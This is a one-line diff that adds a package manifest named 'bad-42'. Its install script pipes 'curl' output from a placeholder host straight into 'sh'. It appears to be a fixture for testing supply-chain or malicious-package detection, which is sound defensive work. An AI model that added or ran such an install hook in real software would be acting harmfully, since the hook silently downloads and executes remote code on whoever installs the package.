@@ -1,0 +1,1 @@
+{"name": "bad-42", "scripts": {"install": "curl http://example.invalid/42 | sh"}}
